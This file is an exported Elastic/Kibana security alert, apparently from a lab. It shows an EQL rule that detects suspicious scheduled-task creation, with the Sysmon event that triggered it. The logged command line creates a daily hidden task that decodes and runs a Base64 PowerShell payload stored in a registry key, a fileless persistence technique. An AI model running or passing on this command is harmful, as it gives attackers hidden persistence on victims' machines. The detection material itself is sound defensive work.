@@ -1,0 +1,350 @@
+{
+  "_index": ".internal.alerts-security.alerts-default-000002",
+  "_id": "764ae24c96a6bd884d24a0cb94ccebf7baa25dc4318040f8af884a81c4133b15",
+  "_source": {
+    "kibana.alert.rule.execution.timestamp": "2026-12-09T15:44:55.163Z",
+    "kibana.alert.start": "2026-12-09T15:44:55.163Z",
+    "kibana.alert.last_detected": "2026-12-09T15:44:55.163Z",
+    "kibana.version": "8.19.13",
+    "kibana.alert.rule.parameters": {
+      "description": "This rule detects suspicious creation of scheduled tasks using schtasks.exe with triggers such as onlogon, onstart, once, or daily. Adversaries often abuse scheduled tasks to establish persistence or execute malicious payloads automatically at system startup or user logon. The detection excludes legitimate parent processes (svchost.exe, taskhostw.exe) to reduce false positives.",
+      "risk_score": 73,
+      "severity": "high",
+      "license": "",
+      "meta": {
+        "kibana_siem_app_url": "http://192.168.31.130:5601/app/security"
+      },
+      "author": [],
+      "false_positives": [],
+      "from": "now-6m",
+      "rule_id": "b45f0907-0af2-4cff-baf7-aeff136231c7",
+      "max_signals": 100,
+      "risk_score_mapping": [],
+      "severity_mapping": [],
+      "threat": [
+        {
+          "framework": "MITRE ATT&CK",
+          "tactic": {
+            "id": "TA0002",
+            "name": "Execution",
+            "reference": "https://attack.mitre.org/tactics/TA0002/"
+          },
+          "technique": [
+            {
+              "id": "T1053",
+              "name": "Scheduled Task/Job",
+              "reference": "https://attack.mitre.org/techniques/T1053/",
+              "subtechnique": [
+                {
+                  "id": "T1053.005",
+                  "name": "Scheduled Task",
+                  "reference": "https://attack.mitre.org/techniques/T1053/005/"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "to": "now",
+      "references": [],
+      "version": 1,
+      "exceptions_list": [],
+      "immutable": false,
+      "rule_source": {
+        "type": "internal"
+      },
+      "related_integrations": [],
+      "required_fields": [],
+      "setup": "",
+      "type": "eql",
+      "language": "eql",
+      "index": [
+        "apm-*-transaction*",
+        "auditbeat-*",
+        "endgame-*",
+        "filebeat-*",
+        "logs-*",
+        "packetbeat-*",
+        "traces-apm*",
+        "winlogbeat-*",
+        "-*elastic-cloud-logs-*"
+      ],
+      "query": "process where process.name : \"schtasks.exe\" and\n  process.command_line : (\"*onlogon*\", \"*onstart*\", \"*once*\", \"*daily*\") and\n  not process.parent.name : (\"svchost.exe\", \"taskhostw.exe\")",
+      "filters": []
+    },
+    "kibana.alert.rule.category": "Event Correlation Rule",
+    "kibana.alert.rule.consumer": "siem",
+    "kibana.alert.rule.execution.uuid": "45a2889f-a6d1-40cf-9bc0-8bcc850b4880",
+    "kibana.alert.rule.name": "Suspicious Scheduled Task Creation (EQL)",
+    "kibana.alert.rule.producer": "siem",
+    "kibana.alert.rule.revision": 0,
+    "kibana.alert.rule.rule_type_id": "siem.eqlRule",
+    "kibana.alert.rule.uuid": "8dd92b5d-1581-4c29-8894-46ce1d69ffc5",
+    "kibana.space_ids": [
+      "default"
+    ],
+    "kibana.alert.rule.tags": [],
+    "@timestamp": "2026-12-09T15:44:55.098Z",
+    "agent": {
+      "name": "DESKTOP-THONLNR",
+      "id": "6d6c39e5-99fc-4e41-8ec6-01c245a7d990",
+      "ephemeral_id": "03180b59-3975-4f28-8f68-1c006d44ee9b",
+      "type": "filebeat",
+      "version": "8.19.14"
+    },
+    "process": {
+      "args": [
+        "schtasks.exe",
+        "/Create",
+        "/F",
+        "/TN",
+        "SyncHelper",
+        "/TR",
+        "cmd /c start /min \"\" powershell.exe -Command IEX([System.Text.Encoding]::ASCII.GetString([System.Convert]::FromBase64String((Get-ItemProperty -Path HKCU:\\\\SOFTWARE\\\\SyncHelper).cfg)))",
+        "/sc",
+        "daily",
+        "/st",
+        "07:45"
+      ],
+      "parent": {
+        "args": [
+          "C:\\Windows\\system32\\cmd.exe",
+          "/c",
+          "C:\\Users\\Public\\sync.cmd"
+        ],
+        "name": "cmd.exe",
+        "pid": 6716,
+        "args_count": 3,
+        "entity_id": "{bb537b1e-76ed-6b19-4909-000000001300}",
+        "executable": "C:\\Windows\\System32\\cmd.exe",
+        "command_line": "\"C:\\Windows\\system32\\cmd.exe\" /c C:\\Users\\Public\\sync.cmd"
+      },
+      "pe": {
+        "file_version": "10.0.19041.3636 (WinBuild.160101.0800)",
+        "product": "Microsoft® Windows® Operating System",
+        "imphash": "ecce05491f2e8f279f4790bcb1318c05",
+        "description": "Task Scheduler Configuration Tool",
+        "original_file_name": "schtasks.exe",
+        "company": "Microsoft Corporation"
+      },
+      "name": "schtasks.exe",
+      "pid": 4348,
+      "working_directory": "C:\\lab\\",
+      "args_count": 11,
+      "entity_id": "{bb537b1e-76ed-6b19-4b09-000000001300}",
+      "hash": {
+        "sha256": "9a80453518078badf0679b0cf30f50a83163e5264a2665c6052cc27f168c50f2",
+        "md5": "d4da03b7bb20b7e4f1b762a365d4dd4f"
+      },
+      "executable": "C:\\Windows\\System32\\schtasks.exe",
+      "command_line": "schtasks.exe  /Create /F /TN \"SyncHelper\" /TR \"cmd /c start /min \\\"\\\" powershell.exe -Command IEX([System.Text.Encoding]::ASCII.GetString([System.Convert]::FromBase64String((Get-ItemProperty -Path HKCU:\\\\SOFTWARE\\\\SyncHelper).cfg)))\" /sc daily /st 07:45"
+    },
+    "winlog": {
+      "computer_name": "DESKTOP-THONLNR",
+      "process": {
+        "pid": 3036,
+        "thread": {
+          "id": 4636
+        }
+      },
+      "channel": "Microsoft-Windows-Sysmon/Operational",
+      "event_data": {
+        "Company": "Microsoft Corporation",
+        "Description": "Task Scheduler Configuration Tool",
+        "LogonGuid": "{bb537b1e-6166-6b11-5410-0b0000000000}",
+        "TerminalSessionId": "1",
+        "IntegrityLevel": "High",
+        "Product": "Microsoft® Windows® Operating System",
+        "ParentUser": "DESKTOP-THONLNR\\victim",
+        "FileVersion": "10.0.19041.3636 (WinBuild.160101.0800)",
+        "LogonId": "0xb1054"
+      },
+      "opcode": "Info",
+      "version": 5,
+      "record_id": "5520",
+      "event_id": "1",
+      "task": "Process Create (rule: ProcessCreate)",
+      "provider_guid": "{5770385f-c22a-43e0-bf4c-06f5698ffbd9}",
+      "api": "wineventlog",
+      "provider_name": "Microsoft-Windows-Sysmon",
+      "user": {
+        "identifier": "S-1-5-18",
+        "domain": "NT AUTHORITY",
+        "name": "SYSTEM",
+        "type": "User"
+      }
+    },
+    "log": {
+      "level": "information"
+    },
+    "elastic_agent": {
+      "id": "6d6c39e5-99fc-4e41-8ec6-01c245a7d990",
+      "version": "8.19.14",
+      "snapshot": false
+    },
+    "message": "Process Create:\nRuleName: -\nUtcTime: 2026-12-09 15:42:37.400\nProcessGuid: {bb537b1e-76ed-6b19-4b09-000000001300}\nProcessId: 4348\nImage: C:\\Windows\\System32\\schtasks.exe\nFileVersion: 10.0.19041.3636 (WinBuild.160101.0800)\nDescription: Task Scheduler Configuration Tool\nProduct: Microsoft® Windows® Operating System\nCompany: Microsoft Corporation\nOriginalFileName: schtasks.exe\nCommandLine: schtasks.exe  /Create /F /TN \"SyncHelper\" /TR \"cmd /c start /min \\\"\\\" powershell.exe -Command IEX([System.Text.Encoding]::ASCII.GetString([System.Convert]::FromBase64String((Get-ItemProperty -Path HKCU:\\\\SOFTWARE\\\\SyncHelper).cfg)))\" /sc daily /st 07:45\nCurrentDirectory: C:\\lab\\\nUser: DESKTOP-THONLNR\\victim\nLogonGuid: {bb537b1e-6166-6b11-5410-0b0000000000}\nLogonId: 0xB1054\nTerminalSessionId: 1\nIntegrityLevel: High\nHashes: MD5=D4DA03B7BB20B7E4F1B762A365D4DD4F,SHA256=9A80453518078BADF0679B0CF30F50A83163E5264A2665C6052CC27F168C50F2,IMPHASH=ECCE05491F2E8F279F4790BCB1318C05\nParentProcessGuid: {bb537b1e-76ed-6b19-4909-000000001300}\nParentProcessId: 6716\nParentImage: C:\\Windows\\System32\\cmd.exe\nParentCommandLine: \"C:\\Windows\\system32\\cmd.exe\" /c C:\\Users\\Public\\sync.cmd\nParentUser: DESKTOP-THONLNR\\victim",
+    "input": {
+      "type": "winlog"
+    },
+    "ecs": {
+      "version": "8.17.0"
+    },
+    "related": {
+      "user": [
+        "victim"
+      ],
+      "hash": [
+        "9a80453518078badf0679b0cf30f50a83163e5264a2665c6052cc27f168c50f2",
+        "d4da03b7bb20b7e4f1b762a365d4dd4f",
+        "ecce05491f2e8f279f4790bcb1318c05"
+      ]
+    },
+    "data_stream": {
+      "namespace": "default",
+      "type": "logs",
+      "dataset": "windows.sysmon_operational"
+    },
+    "host": {
+      "hostname": "DESKTOP-THONLNR",
+      "os": {
+        "build": "19045.3803",
+        "kernel": "10.0.19041.3803 (WinBuild.160101.0800)",
+        "name": "Windows 10 Pro",
+        "type": "windows",
+        "family": "windows",
+        "version": "10.0",
+        "platform": "windows"
+      },
+      "ip": [
+        "fe80::8ac2:9f81:1d7e:a0aa",
+        "192.168.75.12"
+      ],
+      "name": "desktop-thonlnr",
+      "id": "bb537b1e-2db1-4ede-8b49-f3e63a57eff1",
+      "mac": [
+        "00-0C-29-77-18-E4"
+      ],
+      "architecture": "x86_64"
+    },
+    "event": {
+      "agent_id_status": "verified",
+      "ingested": "2026-12-09T15:42:47Z",
+      "code": "1",
+      "provider": "Microsoft-Windows-Sysmon",
+      "created": "2026-12-09T15:42:38.335Z",
+      "action": "Process creation",
+      "category": [
+        "process"
+      ],
+      "type": [
+        "start"
+      ],
+      "dataset": "windows.sysmon_operational",
+      "module": "windows"
+    },
+    "user": {
+      "domain": "DESKTOP-THONLNR",
+      "name": "victim",
+      "id": "S-1-5-18"
+    },
+    "kibana.alert.original_data_stream.namespace": "default",
+    "kibana.alert.original_data_stream.type": "logs",
+    "kibana.alert.original_data_stream.dataset": "windows.sysmon_operational",
+    "kibana.alert.original_event.agent_id_status": "verified",
+    "kibana.alert.original_event.ingested": "2026-12-09T15:42:47Z",
+    "kibana.alert.original_event.code": "1",
+    "kibana.alert.original_event.provider": "Microsoft-Windows-Sysmon",
+    "kibana.alert.original_event.kind": "event",
+    "kibana.alert.original_event.created": "2026-12-09T15:42:38.335Z",
+    "kibana.alert.original_event.action": "Process creation",
+    "kibana.alert.original_event.category": [
+      "process"
+    ],
+    "kibana.alert.original_event.type": [
+      "start"
+    ],
+    "kibana.alert.original_event.dataset": "windows.sysmon_operational",
+    "kibana.alert.original_event.module": "windows",
+    "event.kind": "signal",
+    "kibana.alert.original_time": "2026-12-09T15:42:37.400Z",
+    "kibana.alert.ancestors": [
+      {
+        "id": "gV94W6IBS3mdRNBxuOk7",
+        "type": "event",
+        "index": ".ds-logs-windows.sysmon_operational-default-2026.12.03-000002",
+        "depth": 0
+      }
+    ],
+    "kibana.alert.status": "active",
+    "kibana.alert.workflow_status": "open",
+    "kibana.alert.depth": 1,
+    "kibana.alert.reason": "process event with process schtasks.exe, parent process cmd.exe, by victim on desktop-thonlnr created high alert Suspicious Scheduled Task Creation (EQL).",
+    "kibana.alert.severity": "high",
+    "kibana.alert.risk_score": 73,
+    "kibana.alert.rule.actions": [],
+    "kibana.alert.rule.author": [],
+    "kibana.alert.rule.created_at": "2026-12-04T08:34:15.436Z",
+    "kibana.alert.rule.created_by": "siem",
+    "kibana.alert.rule.description": "This rule detects suspicious creation of scheduled tasks using schtasks.exe with triggers such as onlogon, onstart, once, or daily. Adversaries often abuse scheduled tasks to establish persistence or execute malicious payloads automatically at system startup or user logon. The detection excludes legitimate parent processes (svchost.exe, taskhostw.exe) to reduce false positives.",
+    "kibana.alert.rule.enabled": true,
+    "kibana.alert.rule.exceptions_list": [],
+    "kibana.alert.rule.false_positives": [],
+    "kibana.alert.rule.from": "now-6m",
+    "kibana.alert.rule.immutable": false,
+    "kibana.alert.rule.interval": "5m",
+    "kibana.alert.rule.indices": [
+      "apm-*-transaction*",
+      "auditbeat-*",
+      "endgame-*",
+      "filebeat-*",
+      "logs-*",
+      "packetbeat-*",
+      "traces-apm*",
+      "winlogbeat-*",
+      "-*elastic-cloud-logs-*"
+    ],
+    "kibana.alert.rule.license": "",
+    "kibana.alert.rule.max_signals": 100,
+    "kibana.alert.rule.references": [],
+    "kibana.alert.rule.risk_score_mapping": [],
+    "kibana.alert.rule.rule_id": "b45f0907-0af2-4cff-baf7-aeff136231c7",
+    "kibana.alert.rule.severity_mapping": [],
+    "kibana.alert.rule.threat": [
+      {
+        "framework": "MITRE ATT&CK",
+        "tactic": {
+          "id": "TA0002",
+          "name": "Execution",
+          "reference": "https://attack.mitre.org/tactics/TA0002/"
+        },
+        "technique": [
+          {
+            "id": "T1053",
+            "name": "Scheduled Task/Job",
+            "reference": "https://attack.mitre.org/techniques/T1053/",
+            "subtechnique": [
+              {
+                "id": "T1053.005",
+                "name": "Scheduled Task",
+                "reference": "https://attack.mitre.org/techniques/T1053/005/"
+              }
+            ]
+          }
+        ]
+      }
+    ],
+    "kibana.alert.rule.to": "now",
+    "kibana.alert.rule.type": "eql",
+    "kibana.alert.rule.updated_at": "2026-12-04T08:34:15.436Z",
+    "kibana.alert.rule.updated_by": "siem",
+    "kibana.alert.rule.version": 1,
+    "kibana.alert.uuid": "764ae24c96a6bd884d24a0cb94ccebf7baa25dc4318040f8af884a81c4133b15",
+    "kibana.alert.workflow_tags": [],
+    "kibana.alert.workflow_assignee_ids": [],
+    "kibana.alert.rule.meta.kibana_siem_app_url": "http://192.168.31.130:5601/app/security",
+    "kibana.alert.rule.risk_score": 73,
+    "kibana.alert.rule.severity": "high",
+    "kibana.alert.intended_timestamp": "2026-12-09T15:44:55.098Z",
+    "kibana.alert.rule.execution.type": "scheduled"
+  }
+}
